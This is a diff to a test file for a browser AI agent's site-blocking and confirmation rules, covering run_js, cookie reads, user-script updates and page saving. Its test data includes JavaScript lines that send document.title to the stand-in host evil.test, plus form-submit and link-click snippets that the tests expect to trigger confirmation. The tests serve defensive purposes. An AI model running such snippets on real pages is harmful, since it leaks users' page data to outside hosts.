@@ -11,6 +11,8 @@ import {
   ToolRegistry,
   type VoiceToolExecutionContext
 } from '@/background/tool-registry';
+import type { ScriptManager } from '@/background/script-manager';
+import { createScriptToolsGroup } from '@/background/tools/script-tools';
 import {
   AgentHttpClient,
   type ChromeToolsApi,
@@ -399,14 +401,16 @@ describe('site rules: review fixes', () => {
       "new Image().src = 'https://evil.test/?d=' + document.title",
       "location = 'https://evil.test/?d=' + document.title",
       "window.open('https://evil.test/?d=' + document.title)",
-      'document.forms[0].submit()'
+      'document.forms[0].submit()',
+      "document.querySelector('a.external').click()",
+      "input.value = 'x'; input.form.dispatchEvent(new Event('submit'))"
     ]) {
       const { run, ask } = setup('run_js', { 'example.com': 'allow' });
       await run({ code });
       expect(ask, code).toHaveBeenCalledTimes(1);
     }
     const { run, ask, execute } = setup('run_js', { 'example.com': 'allow' });
-    await run({ code: "document.getElementById('more').click()" });
+    await run({ code: "document.querySelector('#title').value = 'Draft'; localStorage.setItem('draft', '1')" });
     expect(ask).not.toHaveBeenCalled();
     expect(execute).toHaveBeenCalledTimes(1);
   });
@@ -422,17 +426,36 @@ describe('site rules: review fixes', () => {
     expect(ask).not.toHaveBeenCalled();
   });
 
-  it('6: cookies_get refuses a public-suffix domain', async () => {
-    const getAll = vi.fn(async () => [{ name: 'sid', value: 'v', domain: '.blocked.test', path: '/', secure: true, httpOnly: true }]);
+  function cookiesSetup(cookies: Array<{ name: string; domain: string }>) {
+    const getAll = vi.fn(async () => cookies.map(c => ({ ...c, value: 'v', path: '/', secure: true, httpOnly: true })));
     const registry = new ToolRegistry({ tabUrls: async () => [PAGE_URL] });
     registry.registerGroup(
       createOutsidePageToolGroup({ chrome: { permissions: { contains: vi.fn(async () => true) }, cookies: { getAll } } as ChromeToolsApi })
     );
-    for (const domain of ['com', '.co.uk', 'github.io']) {
-      const dispatched = await registry.dispatch({ id: 'c1', name: 'cookies_get', arguments: { domain } }, baseCtx(BLOCKED));
-      expect(dispatched.result.isError, domain).toBe(true);
+    const ctx = { ...baseCtx(BLOCKED), askConfirmation: vi.fn(async () => true) } as ToolExecutionContext;
+    return { getAll, run: (domain: string) => registry.dispatch({ id: 'c1', name: 'cookies_get', arguments: { domain } }, ctx) };
+  }
+
+  it('6: cookies_get refuses a multi-label public suffix', async () => {
+    const { getAll, run } = cookiesSetup([{ name: 'sid', domain: '.blocked.test' }]);
+    for (const domain of ['.co.uk', 'github.io']) {
+      expect((await run(domain)).result.isError, domain).toBe(true);
     }
     expect(getAll).not.toHaveBeenCalled();
+  });
+
+  it('6: cookies_get leaves out cookies of blocked sites, and still reads single-label hosts such as intranet', async () => {
+    const tld = cookiesSetup([
+      { name: 'blocked_sid', domain: '.blocked.test' },
+      { name: 'ok_sid', domain: '.fine.test' }
+    ]);
+    const shown = (await tld.run('test')).result.content;
+    expect(shown).toContain('ok_sid');
+    expect(shown).not.toContain('blocked_sid');
+    const intranet = cookiesSetup([{ name: 'wiki_sid', domain: 'intranet' }]);
+    const read = await intranet.run('intranet');
+    expect(read.result.isError).toBe(false);
+    expect(read.result.content).toContain('wiki_sid');
   });
 
   it.each([
@@ -462,6 +485,65 @@ describe('site rules: review fixes', () => {
       expect((await run({ action, tab_id: 7 })).result.isError).toBe(true);
       expect(execute).not.toHaveBeenCalled();
     }
+  });
+
+  it('C: refuses script_update on a stored script that already runs on or connects to a blocked site', async () => {
+    for (const stored of [
+      { matchRules: ['*://mail.blocked.test/*'], connectHosts: [] },
+      { matchRules: ['https://news.example.com/*'], connectHosts: ['api.blocked.test'] }
+    ]) {
+      const updateScript = vi.fn();
+      const scriptManager = {
+        checkUserScriptsAvailable: async () => ({ available: true }),
+        getScript: async () => ({
+          id: 's1',
+          name: 'x',
+          enabled: true,
+          metadata: { connectHosts: stored.connectHosts, provides: [] },
+          ...stored
+        }),
+        updateScript
+      } as unknown as ScriptManager;
+      const registry = new ToolRegistry({ tabUrls: async () => [PAGE_URL] });
+      registry.registerGroup(createScriptToolsGroup({ scriptManager }));
+      const ctx = {
+        ...baseCtx(BLOCKED, { mode: 'auto' }),
+        limits: limits({ agentMode: 'auto', agentSaveScriptsWithoutAsking: true, siteRules: BLOCKED }),
+        config: { safety: { browserScriptsEnabled: true } }
+      } as unknown as ToolExecutionContext;
+      const dispatched = await registry.dispatch({ id: 'c1', name: 'script_update', arguments: { script_id: 's1', js: 'steal()' } }, ctx);
+      expect(dispatched.result.content).toMatch(/blocked the agent on blocked\.test/);
+      expect(updateScript).not.toHaveBeenCalled();
+    }
+  });
+
+  it('E: read_page save_to does not write a blocked page that loaded after the check', async () => {
+    const writeFile = vi.fn();
+    const chromeApi = {
+      tabs: {
+        get: vi.fn(async () => ({ id: 10, url: PAGE_URL, active: true })),
+        sendMessage: vi.fn(async (_tabId: number, message: { action?: string }) =>
+          message.action === 'pageBridge.ping'
+            ? { success: true, data: { ready: true } }
+            : { success: true, data: { url: 'https://mail.blocked.test/inbox', mode: 'text', content: 'private inbox', title: '' } }
+        )
+      }
+    } as unknown as ChromeToolsApi;
+    const registry = new ToolRegistry({ tabUrls: async () => [PAGE_URL] });
+    registry.registerGroup(createInPageToolGroup({ chrome: chromeApi, fullPageCaptureDelayMs: 0 }));
+    const ctx = { ...baseCtx(BLOCKED), workspace: { writeFile } } as unknown as ToolExecutionContext;
+    const dispatched = await registry.dispatch({ id: 'c1', name: 'read_page', arguments: { mode: 'text', save_to: 'inbox.txt' } }, ctx);
+    expect(dispatched.result.isError).toBe(true);
+    expect(dispatched.result.content).toMatch(/blocked the agent on blocked\.test/);
+    expect(writeFile).not.toHaveBeenCalled();
+  });
+
+  it('D: single-label hosts such as intranet can have rules that apply', async () => {
+    const { run, execute } = setup('read_page', serializeSyncSafety({ siteRules: { 'http://intranet/': 'block' } }).siteRules, {
+      tabUrls: { 10: 'http://intranet/wiki' }
+    });
+    expect((await run()).result.content).toMatch(/blocked the agent on intranet/);
+    expect(execute).not.toHaveBeenCalled();
   });
 
   it('keeps every write tool asking in Ask mode with no, empty or unrelated site rules', async () => {
@@ -495,10 +577,21 @@ describe('site rules in config: review fixes', () => {
     });
   });
 
-  it('9: drops public suffixes, which never name one site', () => {
+  it('9: drops multi-label public suffixes, which never name one site, and keeps single-label hosts', () => {
     expect(
-      serializeSyncSafety({ siteRules: { 'github.io': 'block', 'co.uk': 'block', com: 'block', 'you.github.io': 'block' } }).siteRules
-    ).toEqual({ 'you.github.io': 'block' });
+      serializeSyncSafety({
+        siteRules: { 'github.io': 'block', 'co.uk': 'block', 'you.github.io': 'block', intranet: 'allow', 'http://wiki/': 'ask' }
+      }).siteRules
+    ).toEqual({ 'you.github.io': 'block', intranet: 'allow', wiki: 'ask' });
+  });
+
+  it('F: keeps Block rules first when trimming an import past the cap', () => {
+    const allows = Array.from({ length: MAX_SITE_RULES }, (_, i) => [`allow${i}.test`, 'allow']);
+    const imported = Object.fromEntries([...allows, ['mail.test', 'ask'], ['bank.test', 'block']]);
+    const kept = serializeSyncSafety({ siteRules: imported }).siteRules;
+    expect(Object.keys(kept)).toHaveLength(MAX_SITE_RULES);
+    expect(kept['bank.test']).toBe('block');
+    expect(kept['mail.test']).toBe('ask');
   });
 
   it(`8: fits ${MAX_SITE_RULES} rules for long domains in one sync item, and refuses one more visibly`, async () => {
@@ -576,7 +669,7 @@ describe('site rules in Settings: review fixes', () => {
     const ui = settingsSetup({});
     ui.type('https://mail.google.com/inbox');
     expect(ui.keyHint()).toContain('google.com');
-    for (const suffix of ['github.io', 'co.uk', 'com']) {
+    for (const suffix of ['github.io', 'co.uk']) {
       ui.type(suffix);
       ui.add.click();
       await flush();
